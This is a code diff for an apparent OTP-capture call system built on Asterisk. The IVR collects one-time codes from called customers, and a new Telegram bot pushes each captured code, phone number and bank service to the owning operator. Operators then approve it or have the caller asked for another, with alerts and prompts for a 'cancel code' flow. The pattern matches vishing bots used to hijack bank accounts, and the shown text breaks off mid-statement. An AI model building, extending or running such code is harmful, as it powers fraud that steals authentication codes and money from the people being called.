@@ -2716,6 +2716,9 @@ app.use('/api', apiRateLimiter, (req, res, next) => {
   if (req.path === '/health' || req.path === '/auth/login' || req.path === '/auth/logout') {
     return next();
   }
+  if (req.path === '/telegram/webhook') {
+    return next();
+  }
   if (INTERNAL_WEBHOOK_PATHS.has(req.path)) {
     if (isInternalAsteriskWebhook(req)) {
       return next();
@@ -2950,6 +2953,26 @@ function normalizeUserRecordForStorage(u: any, prev?: any): any {
       merged.carrierId = rawCarrier;
       merged.assignedCarrierId = rawCarrier;
     }
+  }
+  if (u && 'telegramChatId' in u) {
+    const rawChat = String(u.telegramChatId ?? '').trim();
+    if (!rawChat) {
+      delete merged.telegramChatId;
+    } else if (/^-?\d{5,20}$/.test(rawChat)) {
+      merged.telegramChatId = rawChat;
+    } else if (prev?.telegramChatId && /^-?\d{5,20}$/.test(String(prev.telegramChatId))) {
+      merged.telegramChatId = String(prev.telegramChatId);
+    } else {
+      delete merged.telegramChatId;
+    }
+  }
+  if (u && 'telegramEnabled' in u) {
+    merged.telegramEnabled = u.telegramEnabled !== false;
+  } else if (merged.telegramEnabled === undefined) {
+    merged.telegramEnabled = true;
+  }
+  if (u && 'telegramNotifyPress1' in u) {
+    merged.telegramNotifyPress1 = Boolean(u.telegramNotifyPress1);
   }
   delete merged.password;
   delete merged.effectiveMembership;
@@ -8685,17 +8708,15 @@ app.post('/api/asterisk/otp/verify', requireActiveMembership, (req, res) => {
     }
 
     const authUser = (req as any).authUser;
-    const item = capturedOtpHistory.find((r) => r.id === id || (number && r.number === number));
+    const strictOwn = !isGlobalAdminUser(authUser);
+    const item =
+      (id ? capturedOtpHistory.find((r) => r.id === id) : undefined) ||
+      capturedOtpHistory.find(
+        (r) => canUserAccessOtpRecord(authUser, r, strictOwn) && Boolean(number && r.number === number)
+      );
     if (item) {
-      if (!isGlobalAdminUser(authUser)) {
-        if (authUser?.tenantId && item.tenantId && String(item.tenantId) !== String(authUser.tenantId)) {
-          return res.status(403).json({ success: false, error: 'No autorizado para modificar OTP de otro Call Center.' });
-        }
-        if (!isAdminUser(authUser) && Array.isArray(authUser?.assignedExtensions) && authUser.assignedExtensions.length > 0 && item.agent) {
-          if (!authUser.assignedExtensions.map(String).includes(String(item.agent))) {
-            return res.status(403).json({ success: false, error: 'No autorizado para modificar OTP de otra extensión.' });
-          }
-        }
+      if (!canUserAccessOtpRecord(authUser, item, strictOwn)) {
+        return res.status(403).json({ success: false, error: 'No autorizado para modificar OTP de otro usuario.' });
       }
       item.status = status;
       saveStoredOtpHistory(capturedOtpHistory);
@@ -11105,6 +11126,7 @@ interface CapturedOtpItem {
   status: 'valid' | 'invalid' | 'pending';
   agent?: string;
   tenantId?: string; // Call Center / Tenant ID para partición de base de datos
+  userId?: string; // Usuario propietario de la llamada/cliente que originó el OTP
 }
 
 function loadStoredOtpHistory(): CapturedOtpItem[] {
@@ -11127,6 +11149,58 @@ function saveStoredOtpHistory(list: CapturedOtpItem[]) {
 let capturedOtpHistory: CapturedOtpItem[] = loadStoredOtpHistory();
 let lastAstDbSyncTime = 0;
 let isSyncingAstDb = false;
+
+function resolveUniqueUserIdForExtension(agentExten?: string, tenantId?: string): string | undefined {
+  const cleanExt = String(agentExten || '').trim();
+  if (!cleanExt || cleanExt === 'ringall' || cleanExt === 'all' || cleanExt.includes('&')) return undefined;
+  try {
+    const users = loadStoredUsers();
+    const matches = users.filter((u: any) => {
+      if (!u || u.status === 'suspended') return false;
+      if (tenantId && u.tenantId && String(u.tenantId) !== String(tenantId)) return false;
+      const exts = Array.isArray(u.assignedExtensions) ? u.assignedExtensions.map((x: any) => String(x).trim()) : [];
+      return exts.includes(cleanExt);
+    });
+    if (matches.length === 1 && matches[0]?.id) {
+      return String(matches[0].id);
+    }
+  } catch (_) {}
+  return undefined;
+}
+
+function canUserAccessOtpRecord(authUser: any, record: any, strictOwn = false): boolean {
+  if (!authUser || !record) return false;
+  if (!strictOwn && isGlobalAdminUser(authUser)) return true;
+
+  if (authUser.tenantId) {
+    if (record.tenantId && String(record.tenantId) !== String(authUser.tenantId)) {
+      return false;
+    }
+  } else if (record.tenantId && !isGlobalAdminUser(authUser)) {
+    return false;
+  }
+
+  // Propiedad estricta por usuario: si el OTP pertenece a un usuario específico, NINGÚN otro usuario puede verlo/validarlo
+  if (record.userId) {
+    return Boolean(authUser.id && String(record.userId) === String(authUser.id));
+  }
+
+  // Registros heredados o de llamada directa sin userId: exigir extensión asignada exclusiva (nunca ringall ni vacío)
+  const userAssignedExts = Array.isArray(authUser.assignedExtensions)
+    ? authUser.assignedExtensions.map((x: any) => String(x).trim()).filter(Boolean)
+    : [];
+  if (userAssignedExts.length === 0) return false;
+
+  const recAgent = record.agent ? String(record.agent).trim() : '';
+  if (recAgent && recAgent !== 'ringall' && recAgent !== 'all') {
+    const agentParts = recAgent.split('&').map((s: string) => s.trim()).filter(Boolean);
+    if (agentParts.some((ext: string) => userAssignedExts.includes(ext))) {
+      return true;
+    }
+  }
+  const recNum = record.number ? String(record.number).trim() : '';
+  return Boolean(recNum && userAssignedExts.includes(recNum));
+}
 
 // Endpoint to receive OTP captures from Asterisk curl (GET or POST) or AMI
 app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, res) => {
@@ -11194,14 +11268,26 @@ app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, r
     const cleanStatus = (status === 'valid' || status === 'invalid') ? status : 'pending';
     const cleanAgent = (agent && agent !== 'ringall' && agent !== 'all') ? String(agent).trim() : undefined;
     const cleanTenantId = tenantId ? String(tenantId).trim() : undefined;
+    const rawUserId = userId ? String(userId).trim() : '';
+    const callRefUserId =
+      activeCallRef?.userId && (!rawUserId || String(activeCallRef.userId).trim() === rawUserId)
+        ? String(activeCallRef.userId).trim()
+        : '';
+    const cleanUserId =
+      rawUserId ||
+      callRefUserId ||
+      resolveUniqueUserIdForExtension(cleanAgent, cleanTenantId) ||
+      undefined;
 
-    // Bring or create to the very top (index 0), keeping separate records per agent
-    const existingIndex = capturedOtpHistory.findIndex(
-      (r) =>
-        (r.number === cleanNumber || (norm10(r.number) && norm10(r.number) === norm10(cleanNumber))) &&
-        r.otp === cleanOtp &&
-        (!cleanAgent || !r.agent || r.agent === cleanAgent)
-    );
+    // Bring or create to the very top (index 0), keeping separate records per user and agent
+    const existingIndex = capturedOtpHistory.findIndex((r) => {
+      const numOk = r.number === cleanNumber || (norm10(r.number) && norm10(r.number) === norm10(cleanNumber));
+      if (!numOk || r.otp !== cleanOtp) return false;
+      const recUserId = r.userId ? String(r.userId).trim() : '';
+      if (cleanUserId && recUserId !== cleanUserId) return false;
+      if (!cleanUserId && recUserId) return false;
+      return !cleanAgent || !r.agent || r.agent === cleanAgent;
+    });
     let record: CapturedOtpItem;
     if (existingIndex >= 0) {
       record = capturedOtpHistory.splice(existingIndex, 1)[0];
@@ -11213,7 +11299,7 @@ app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, r
       if (service) record.service = String(service);
       if (cleanAgent) record.agent = cleanAgent;
       if (cleanTenantId) record.tenantId = cleanTenantId;
-      if (userId || activeCallRef?.userId) (record as any).userId = String(userId || activeCallRef?.userId);
+      if (cleanUserId) record.userId = cleanUserId;
     } else {
       record = {
         id: 'otp-' + Date.now() + '-' + Math.random().toString(36).substring(2, 6),
@@ -11226,22 +11312,27 @@ app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, r
         status: cleanStatus,
         agent: cleanAgent,
         tenantId: cleanTenantId,
-        ...(userId || activeCallRef?.userId ? { userId: String(userId || activeCallRef?.userId) } : {}),
-      } as any;
+        ...(cleanUserId ? { userId: cleanUserId } : {}),
+      };
     }
     capturedOtpHistory.unshift(record);
     if (capturedOtpHistory.length > 300) capturedOtpHistory.pop();
     saveStoredOtpHistory(capturedOtpHistory);
     lastAstDbSyncTime = 0; // Invalidate cache so polling gets updated immediately
 
-    // Sync captured OTP directly into active callStatusStore entries so call/status & live/calls update instantly
+    // Sync captured OTP directly into active callStatusStore entries ONLY belonging to the same user
     if (cleanStatus === 'pending') {
       const storeKeys = Array.from(new Set([rawNumForCall, cleanNumber, clean10, clean10.length === 10 ? `1${clean10}` : ''].filter(Boolean)));
       for (const sk of storeKeys) {
         const entry = callStatusStore.get(sk);
-        if (entry && entry.status !== 'ended' && entry.status !== 'machine' && entry.status !== 'machine_detected') {
+        const sameOwner =
+          !cleanUserId ||
+          !entry?.userId ||
+          String(entry.userId).trim() === cleanUserId;
+        if (entry && sameOwner && entry.status !== 'ended' && entry.status !== 'machine' && entry.status !== 'machine_detected') {
           (entry as any).capturedOtp = cleanOtp;
           (entry as any).otpStatus = cleanStatus;
+          if (cleanUserId && !entry.userId) entry.userId = cleanUserId;
           delete (entry as any).cancelDecision;
           if (
             entry.status === 'asking_otp' ||
@@ -11262,7 +11353,7 @@ app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, r
       }
     }
 
-    console.log(`[PRODUCCIÓN] ⭐ ¡NUEVO CÓDIGO OTP CAPTURADO!: [${cleanOtp}] - Tel: ${cleanNumber} (Ext: ${exten || 'IVR'}, Agente: ${record.agent || 'pendiente'}, Call Center Tenant: ${record.tenantId || 'Global'})`);
+    console.log(`[PRODUCCIÓN] ⭐ ¡NUEVO CÓDIGO OTP CAPTURADO!: [${cleanOtp}] - Tel: ${cleanNumber} (Ext: ${exten || 'IVR'}, Usuario: ${record.userId || 'N/A'}, Agente: ${record.agent || 'pendiente'}, Call Center Tenant: ${record.tenantId || 'Global'})`);
 
     // Synchronize to Asterisk AstDB cleanly before responding (bounded 400ms wait avoids race with operator click)
     const numKeys = Array.from(new Set([rawNumber, cleanNumber, clean10, clean10.length === 10 ? `1${clean10}` : ''].filter(Boolean)));
@@ -11290,14 +11381,959 @@ app.all('/api/asterisk/otp/capture', requireInternalOrGlobalAdmin, async (req, r
         new Promise((resolve) => setTimeout(resolve, 400)),
       ]);
     }
+    if (cleanStatus === 'pending') {
+      notifyUserOtpOnTelegram(record).catch(() => {});
+    }
+    return res.json({ success: true, recordId: record.id, userId: record.userId || null, count: capturedOtpHistory.length });
   }
-  res.json({ success: true, count: capturedOtpHistory.length, records: capturedOtpHistory.slice(0, 10) });
+  res.json({ success: true, count: capturedOtpHistory.length });
+});
+
+// ==========================================================
+// TELEGRAM OTP BOT ENGINE (NOTIFICACIONES + APROBACIÓN EN VIVO)
+// ==========================================================
+const TELEGRAM_CHAT_ID_REGEX = /^-?\d{5,20}$/;
+let telegramBotUsername = '';
+let telegramPollingActive = false;
+let telegramPollingStarted = false;
+
+interface TrackedTelegramOtpMsg {
+  chatId: string;
+  messageId: number;
+  number: string;
+  otp: string;
+  service: string;
+  agent?: string;
+}
+
+const telegramOtpMessageMap = new Map<string, TrackedTelegramOtpMsg>();
+const telegramPress1CooldownMap = new Map<string, number>();
+
+function getTelegramEnvConfig() {
+  const botToken = String(process.env.TELEGRAM_BOT_TOKEN || '').trim();
+  const webhookSecret = String(process.env.TELEGRAM_WEBHOOK_SECRET || '').trim();
+  return {
+    botToken,
+    webhookSecret,
+    configured: botToken.length >= 20 && botToken.includes(':'),
+  };
+}
+
+function isValidTelegramChatId(val: any): boolean {
+  const s = String(val ?? '').trim();
+  return TELEGRAM_CHAT_ID_REGEX.test(s);
+}
+
+function escapeTelegramHtml(val: any): string {
+  return String(val ?? '')
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;');
+}
+
+async function telegramApiRequest(method: string, payload: Record<string, any> = {}, timeoutMs = 8500): Promise<any> {
+  const { botToken, configured } = getTelegramEnvConfig();
+  if (!configured) {
+    return { ok: false, error_code: 503, description: 'TELEGRAM_BOT_TOKEN no configurado en el servidor.' };
+  }
+  const safeMethod = String(method || '').replace(/[^a-zA-Z0-9_]/g, '');
+  if (!safeMethod) {
+    return { ok: false, error_code: 400, description: 'Método Telegram inválido.' };
+  }
+  const url = `https://api.telegram.org/bot${botToken}/${safeMethod}`;
+  try {
+    const resp = await fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+      signal: AbortSignal.timeout(timeoutMs),
+    });
+    const json = await resp.json().catch(() => ({ ok: false, description: `HTTP ${resp.status}` }));
+    return json;
+  } catch (err: any) {
+    return { ok: false, description: err?.message || 'Error de conexión con api.telegram.org' };
+  }
+}
+
+function isUserEligibleForTelegramOps(user: any): boolean {
+  if (!user || user.status === 'inactive' || user.status === 'suspended') return false;
+  if (isGlobalAdminUser(user)) return true;
+  try {
+    const eff = resolveEffectiveMembershipForUser(user);
+    return Boolean(eff.exempt || eff.isActive);
+  } catch (_) {
+    return false;
+  }
+}
+
+function resolveTelegramTargetUser(opts: { userId?: string; agent?: string; tenantId?: string }): any | null {
+  const users = loadStoredUsers();
+  let matched: any = null;
+  if (opts.userId) {
+    matched = users.find((u: any) => u && String(u.id) === String(opts.userId)) || null;
+  }
+  if (!matched && opts.agent) {
+    const resolvedId = resolveUniqueUserIdForExtension(opts.agent, opts.tenantId);
+    if (resolvedId) {
+      matched = users.find((u: any) => u && String(u.id) === String(resolvedId)) || null;
+    }
+  }
+  if (!matched) return null;
+  if (!isUserEligibleForTelegramOps(matched)) return null;
+  if (matched.telegramEnabled === false) return null;
+  if (!isValidTelegramChatId(matched.telegramChatId)) return null;
+  return matched;
+}
+
+function buildTelegramOtpCardPayload(record: CapturedOtpItem) {
+  const safeNumber = escapeTelegramHtml(record.number || 'Desconocido');
+  const safeService = escapeTelegramHtml(record.service || 'Captura OTP');
+  const safeOtp = escapeTelegramHtml(record.otp || '');
+  const safeAgent = record.agent ? escapeTelegramHtml(record.agent) : 'N/A';
+  const safeTime = escapeTelegramHtml(record.timestamp || new Date().toLocaleTimeString());
+
+  const text = [
+    '🔐 <b>NUEVO CÓDIGO OTP CAPTURADO</b>',
+    '',
+    `📱 <b>Número:</b> <code>${safeNumber}</code>`,
+    `🏦 <b>Servicio:</b> ${safeService}`,
+    `🎧 <b>Extensión:</b> <code>${safeAgent}</code>`,
+    `🕒 <b>Hora:</b> ${safeTime}`,
+    '',
+    `🔑 <b>Código (toca para copiar):</b> <code>${safeOtp}</code>`,
+    '',
+    '👇 <i>Elige una acción inmediata para responder en la llamada en vivo:</i>',
+  ].join('\n');
+
+  const validData = `otp:valid:${record.id}`.slice(0, 64);
+  const invalidData = `otp:invalid:${record.id}`.slice(0, 64);
+
+  return {
+    text,
+    parse_mode: 'HTML',
+    reply_markup: {
+      inline_keyboard: [
+        [
+          { text: '✅ Aprobar (Válido)', callback_data: validData },
+          { text: '❌ Rechazar (Pedir otro)', callback_data: invalidData },
+        ],
+      ],
+    },
+  };
+}
+
+async function notifyUserOtpOnTelegram(record: CapturedOtpItem): Promise<void> {
+  const { configured } = getTelegramEnvConfig();
+  if (!configured || !record?.otp) return;
+
+  const owner = resolveTelegramTargetUser({
+    userId: record.userId,
+    agent: record.agent,
+    tenantId: record.tenantId,
+  });
+  if (!owner) return;
+
+  const chatId = String(owner.telegramChatId).trim();
+  const payload = buildTelegramOtpCardPayload(record);
+  const resp = await telegramApiRequest('sendMessage', {
+    chat_id: chatId,
+    ...payload,
+  });
+  if (resp?.ok && resp?.result?.message_id) {
+    telegramOtpMessageMap.set(record.id, {
+      chatId,
+      messageId: Number(resp.result.message_id),
+      number: record.number,
+      otp: record.otp,
+      service: record.service || 'Captura OTP',
+      agent: record.agent,
+    });
+    if (telegramOtpMessageMap.size > 500) {
+      const oldestKey = telegramOtpMessageMap.keys().next().value;
+      if (oldestKey) telegramOtpMessageMap.delete(oldestKey);
+    }
+  }
+}
+
+async function notifyUserPress1OnTelegram(callState: CallState): Promise<void> {
+  const { configured } = getTelegramEnvConfig();
+  if (!configured || !callState?.number) return;
+
+  const owner = resolveTelegramTargetUser({
+    userId: callState.userId,
+    agent: callState.agent,
+    tenantId: callState.tenantId,
+  });
+  if (!owner || owner.telegramNotifyPress1 !== true) return;
+
+  const clean10 = callState.number.length === 11 && callState.number.startsWith('1')
+    ? callState.number.substring(1)
+    : callState.number;
+  const dedupeKey = `${owner.id}_${clean10}`;
+  const lastSentAt = telegramPress1CooldownMap.get(dedupeKey) || 0;
+  if (Date.now() - lastSentAt < 25000) return;
+  telegramPress1CooldownMap.set(dedupeKey, Date.now());
+  if (telegramPress1CooldownMap.size > 500) {
+    const oldestKey = telegramPress1CooldownMap.keys().next().value;
+    if (oldestKey) telegramPress1CooldownMap.delete(oldestKey);
+  }
+
+  const safeNumber = escapeTelegramHtml(callState.number);
+  const safeAgent = escapeTelegramHtml(callState.agent || 'Asignada');
+  const isCancelMode = callState.mode === 'cancel_code';
+  const text = [
+    '🔔 <b>¡CLIENTE PRESIONÓ 1 EN VIVO!</b>',
+    '',
+    `📱 <b>Número:</b> <code>${safeNumber}</code>`,
+    `🎧 <b>Extensión:</b> <code>${safeAgent}</code>`,
+    isCancelMode
+      ? '🛡️ <b>Modo:</b> Código de Cancelación (envíale el código y pulsa el botón abajo)'
+      : '🎧 <b>Estado:</b> En atención / IVR esperando interacción.',
+  ].join('\n');
+
+  const body: Record<string, any> = {
+    chat_id: String(owner.telegramChatId).trim(),
+    text,
+    parse_mode: 'HTML',
+  };
+  if (isCancelMode && clean10) {
+    body.reply_markup = {
+      inline_keyboard: [
+        [{ text: '📤 Ya Envié el Código → Pedir Dígitos', callback_data: `cancel_sent:${clean10}`.slice(0, 64) }],
+      ],
+    };
+  }
+  await telegramApiRequest('sendMessage', body);
+}
+
+async function syncTelegramMessageAfterDecision(
+  recordId: string | undefined,
+  status: 'valid' | 'invalid',
+  otpCode: string,
+  phoneNumber: string,
+  sourceLabel: string
+): Promise<void> {
+  const { configured } = getTelegramEnvConfig();
+  if (!configured || !recordId) return;
+  const tracked = telegramOtpMessageMap.get(recordId);
+  if (!tracked) return;
+
+  const badge = status === 'valid' ? '✅ APROBADO (VÁLIDO)' : '❌ RECHAZADO (PIDIENDO OTRO)';
+  const safeNum = escapeTelegramHtml(phoneNumber || tracked.number);
+  const safeOtp = escapeTelegramHtml(otpCode || tracked.otp);
+  const safeSrv = escapeTelegramHtml(tracked.service || 'Captura OTP');
+  const safeSrc = escapeTelegramHtml(sourceLabel);
+
+  const editedText = [
+    `<b>${badge}</b>`,
+    '',
+    `📱 <b>Número:</b> <code>${safeNum}</code>`,
+    `🏦 <b>Servicio:</b> ${safeSrv}`,
+    `🔑 <b>Código:</b> <code>${safeOtp}</code>`,
+    `⚡ <b>Decidido desde:</b> ${safeSrc} (${escapeTelegramHtml(new Date().toLocaleTimeString())})`,
+  ].join('\n');
+
+  await telegramApiRequest('editMessageText', {
+    chat_id: tracked.chatId,
+    message_id: tracked.messageId,
+    text: editedText,
+    parse_mode: 'HTML',
+    reply_markup: { inline_keyboard: [] },
+  });
+  telegramOtpMessageMap.delete(recordId);
+}
+
+async function executeOtpDecision(
+  authUser: any,
+  params: { id?: string; otp?: string; number?: string; status: string; action?: string; agent?: string },
+  strictOwn: boolean
+): Promise<{
+  ok: boolean;
+  statusCode: number;
+  error?: string;
+  message?: string;
+  status?: 'valid' | 'invalid';
+  returnAgent?: string;
+  targetRecord?: CapturedOtpItem;
+}> {
+  const { id, otp, number, status, action, agent } = params;
+  if (!status || (status !== 'valid' && status !== 'invalid')) {
+    return { ok: false, statusCode: 400, error: 'El estado debe ser "valid" o "invalid"' };
+  }
+
+  const normDigits = (v: any) => String(v || '').replace(/[^0-9]/g, '');
+  const normLast10 = (v: any) => {
+    const d = normDigits(v);
+    return d.length >= 10 ? d.slice(-10) : d;
+  };
+  const reqNum10 = normLast10(number);
+  const reqOtp = otp ? String(otp).replace(/[^0-9*#]/g, '').trim() : '';
+
+  const accessibleRecords = capturedOtpHistory.filter((r) => canUserAccessOtpRecord(authUser, r, strictOwn));
+  let targetRecord: CapturedOtpItem | undefined;
+  if (id) {
+    targetRecord = capturedOtpHistory.find((r) => r.id === id);
+    if (targetRecord && !canUserAccessOtpRecord(authUser, targetRecord, strictOwn)) {
+      return { ok: false, statusCode: 403, error: 'No autorizado para validar códigos OTP de otro usuario.' };
+    }
+  }
+  if (!targetRecord && number && reqOtp) {
+    targetRecord = accessibleRecords.find((r) =>
+      (r.number === number || (reqNum10 && normLast10(r.number) === reqNum10)) && r.otp === reqOtp
+    );
+  }
+  if (!targetRecord && number) {
+    targetRecord = accessibleRecords.find((r) =>
+      r.number === number || (reqNum10 && normLast10(r.number) === reqNum10)
+    );
+  }
+  if (!targetRecord && reqOtp) {
+    targetRecord = accessibleRecords.find((r) => r.otp === reqOtp);
+  }
+
+  if (!targetRecord && strictOwn && (number || reqOtp)) {
+    const cleanReqNum = normDigits(number);
+    const cleanReq10 = cleanReqNum.length === 11 && cleanReqNum.startsWith('1') ? cleanReqNum.substring(1) : cleanReqNum;
+    const callOwnerCheck = cleanReqNum
+      ? (callStatusStore.get(cleanReqNum) || callStatusStore.get(cleanReq10) || callStatusStore.get(`1${cleanReq10}`))
+      : undefined;
+    if (callOwnerCheck && !canUserAccessCall(authUser, callOwnerCheck, true)) {
+      return { ok: false, statusCode: 403, error: 'No autorizado para validar llamadas de otro usuario.' };
+    }
+  }
+
+  if (id && !targetRecord) {
+    return { ok: false, statusCode: 404, error: 'Registro OTP no encontrado o expirado.' };
+  }
+
+  if (targetRecord) {
+    targetRecord.status = status;
+    saveStoredOtpHistory(capturedOtpHistory);
+  }
+
+  lastAstDbSyncTime = 0;
+
+  const cleanNum = normDigits(number) || normDigits(targetRecord?.number);
+  const clean10 = cleanNum.length === 11 && cleanNum.startsWith('1') ? cleanNum.substring(1) : (cleanNum.length > 10 ? cleanNum.slice(-10) : cleanNum);
+  const effectiveOtp = reqOtp || (targetRecord?.otp ? String(targetRecord.otp).replace(/[^0-9*#]/g, '').trim() : '');
+
+  const cleanAgentParam = (agent && agent !== 'ringall' && agent !== 'all') ? String(agent).replace(/[^a-zA-Z0-9_\-&]/g, '') : undefined;
+  let returnAgent = cleanAgentParam;
+  if (!returnAgent && targetRecord?.agent && targetRecord.agent !== 'ringall' && targetRecord.agent !== 'all') {
+    returnAgent = String(targetRecord.agent).replace(/[^a-zA-Z0-9_\-&]/g, '');
+  }
+  if (!returnAgent && cleanNum) {
+    const callInfo = callStatusStore.get(cleanNum) || callStatusStore.get(clean10) || callStatusStore.get(`1${clean10}`);
+    if (callInfo && canUserAccessCall(authUser, callInfo, strictOwn) && callInfo.agent && callInfo.agent !== 'ringall' && callInfo.agent !== 'all') {
+      returnAgent = String(callInfo.agent).replace(/[^a-zA-Z0-9_\-&]/g, '');
+    }
+  }
+
+  const candidateKeysSet = new Set<string>();
+  const addCandidateVariants = (rawVal: any) => {
+    const s = String(rawVal || '').trim();
+    const d = normDigits(s);
+    if (s && /^[a-zA-Z0-9_+.\-]+$/.test(s)) candidateKeysSet.add(s);
+    if (d) {
+      candidateKeysSet.add(d);
+      const d10 = d.length >= 10 ? d.slice(-10) : d;
+      candidateKeysSet.add(d10);
+      if (d10.length === 10) candidateKeysSet.add(`1${d10}`);
+    }
+  };
+  addCandidateVariants(number);
+  addCandidateVariants(targetRecord?.number);
+  const candidateKeys = Array.from(candidateKeysSet);
+
+  const agentPartsForDb = returnAgent
+    ? Array.from(new Set([returnAgent, ...returnAgent.split('&').map((s) => s.trim()).filter(Boolean)]))
+    : [];
+
+  const dbWrites: Promise<any>[] = [];
+  for (const nk of candidateKeys) {
+    dbWrites.push(executeAsteriskCommand(`database put otp_status "${nk}" "${status}"`).catch(() => {}));
+    for (const ag of agentPartsForDb) {
+      dbWrites.push(executeAsteriskCommand(`database put otp_status "${nk}_${ag}" "${status}"`).catch(() => {}));
+    }
+    if (status === 'valid' && returnAgent) {
+      dbWrites.push(
+        executeAsteriskCommand(`database put last_picked_agent "${nk}" "${returnAgent}"`).catch(() => {}),
+        executeAsteriskCommand(`database put last_agent_call "${nk}" "${returnAgent}"`).catch(() => {}),
+        executeAsteriskCommand(`database put ivr_vars "${nk}_agent_exten" "${returnAgent}"`).catch(() => {})
+      );
+    }
+    if (action === 'request_retry' || status === 'invalid') {
+      dbWrites.push(
+        executeAsteriskCommand(`database del otp_codes "${nk}"`).catch(() => {}),
+        executeAsteriskCommand(`database del otp_captures "${nk}"`).catch(() => {})
+      );
+    }
+  }
+
+  if (effectiveOtp) {
+    dbWrites.push(executeAsteriskCommand(`database put otp_status "${effectiveOtp}" "${status}"`).catch(() => {}));
+  }
+
+  if (cleanNum) {
+    const activeMemCall = callStatusStore.get(cleanNum) || callStatusStore.get(clean10) || callStatusStore.get(`1${clean10}`);
+    if (activeMemCall && canUserAccessCall(authUser, activeMemCall, strictOwn)) {
+      activeMemCall.cancelDecision = status;
+      (activeMemCall as any).otpStatus = status;
+      if (status === 'invalid') {
+        delete (activeMemCall as any).capturedOtp;
+      }
+      if (status === 'invalid' && activeMemCall.status !== 'ended') {
+        activeMemCall.status = activeMemCall.mode === 'cancel_code' ? 'cancel_invalid' : 'otp_invalid';
+      } else if (status === 'valid' && activeMemCall.status !== 'ended') {
+        activeMemCall.status = activeMemCall.mode === 'cancel_code' ? 'cancel_valid' : 'otp_valid';
+      }
+      activeMemCall.timestamp = Date.now();
+      callStatusStore.set(cleanNum, activeMemCall);
+      if (clean10) callStatusStore.set(clean10, activeMemCall);
+      if (clean10.length === 10) callStatusStore.set(`1${clean10}`, activeMemCall);
+    }
+  }
+
+  if (dbWrites.length > 0) {
+    await Promise.all(dbWrites);
+  }
+
+  console.log(`[DECISIÓN AGENTE] OTP ${effectiveOtp || ''} para ${cleanNum || targetRecord?.number || 'destino'} marcado como: [${status.toUpperCase()}] -> Retorno: ${returnAgent || 'agente asignado'} (Keys: ${candidateKeys.join(', ')})`);
+
+  return {
+    ok: true,
+    statusCode: 200,
+    status,
+    returnAgent,
+    targetRecord,
+    message: `Código marcado como ${status === 'valid' ? 'VÁLIDO (Aprobado)' : 'INVÁLIDO (Rechazado)'} por el agente. Retornando a extensión ${returnAgent || '1001'}.`,
+  };
+}
+
+async function executeCancelCodeSentSignal(authUser: any, number: string, agent?: string) {
+  const cleanNum = number ? String(number).replace(/[^0-9]/g, '') : '';
+  if (!cleanNum) {
+    return { ok: false, statusCode: 400, error: 'Número de destino obligatorio' };
+  }
+  const clean10 = cleanNum.length === 11 && cleanNum.startsWith('1') ? cleanNum.substring(1) : cleanNum;
+  const existingCall =
+    callStatusStore.get(cleanNum) || callStatusStore.get(clean10) || callStatusStore.get(`1${clean10}`);
+
+  if (existingCall && !canUserAccessCall(authUser, existingCall, !isGlobalAdminUser(authUser))) {
+    return { ok: false, statusCode: 403, error: 'No tienes permiso para operar esta llamada.' };
+  }
+
+  const cleanAgent = agent && agent !== 'ringall' && agent !== 'all'
+    ? String(agent).trim()
+    : (existingCall?.agent && existingCall.agent !== 'ringall' ? String(existingCall.agent).trim() : '');
+
+  const dbWrites: Promise<any>[] = [
+    executeAsteriskCommand(`database put cancel_send "${cleanNum}" "send_now"`).catch(() => {}),
+    executeAsteriskCommand(`database put cancel_send "${clean10}" "send_now"`).catch(() => {}),
+    executeAsteriskCommand(`database put cancel_send "1${clean10}" "send_now"`).catch(() => {}),
+  ];
+  if (cleanAgent) {
+    dbWrites.push(
+      executeAsteriskCommand(`database put cancel_send "${cleanNum}_${cleanAgent}" "send_now"`).catch(() => {}),
+      executeAsteriskCommand(`database put cancel_send "${clean10}_${cleanAgent}" "send_now"`).catch(() => {}),
+      executeAsteriskCommand(`database put cancel_send "1${clean10}_${cleanAgent}" "send_now"`).catch(() => {})
+    );
+  }
+
+  if (existingCall) {
+    existingCall.status = 'asking_cancel_code';
+    existingCall.mode = existingCall.mode || 'cancel_code';
+    existingCall.timestamp = Date.now();
+    callStatusStore.set(cleanNum, existingCall);
+    callStatusStore.set(clean10, existingCall);
+    callStatusStore.set(`1${clean10}`, existingCall);
+  }
+
+  await Promise.all(dbWrites);
+  console.log(`[CANCEL CODE SENT] Agente notificó envío de código a ${cleanNum} -> Asterisk solicitando dígitos al cliente`);
+
+  return {
+    ok: true,
+    statusCode: 200,
+    number: cleanNum,
+    status: 'asking_cancel_code',
+    message: 'Aviso enviado a Asterisk. El cliente ahora escuchará la solicitud para digitar su código.',
+  };
+}
+
+function findLinkedUsersForTelegramChatId(chatId: string): any[] {
+  const cleanChat = String(chatId || '').trim();
+  if (!isValidTelegramChatId(cleanChat)) return [];
+  return loadStoredUsers().filter(
+    (u: any) =>
+      u &&
+      u.status !== 'inactive' &&
+      u.status !== 'suspended' &&
+      u.telegramEnabled !== false &&
+      String(u.telegramChatId || '').trim() === cleanChat
+  );
+}
+
+async function handleTelegramUpdate(update: any): Promise<void> {
+  if (!update || typeof update !== 'object') return;
+
+  if (update.message && update.message.chat) {
+    const chatId = String(update.message.chat.id || '').trim();
+    const textRaw = String(update.message.text || '').trim();
+    const cmd = textRaw.split(/\s+/)[0]?.toLowerCase().split('@')[0] || '';
+    if (!isValidTelegramChatId(chatId)) return;
+
+    if (cmd === '/start' || cmd === '/id') {
+      const linked = findLinkedUsersForTelegramChatId(chatId);
+      const linkedNames = linked.map((u: any) => escapeTelegramHtml(u.username || u.name)).join(', ');
+      const lines = [
+        '🤖 <b>Bot OTP Conectado</b>',
+        '',
+        `🆔 <b>Tu Chat ID de Telegram es:</b> <code>${escapeTelegramHtml(chatId)}</code>`,
+        '',
+        linked.length > 0
+          ? `✅ <b>Cuenta vinculada:</b> ${linkedNames}\nRecibirás aquí tus códigos OTP en vivo con botones de Aprobar/Rechazar.\n\nComandos:\n• /pendientes — Ver códigos pendientes\n• /estado — Estado de tu cuenta`
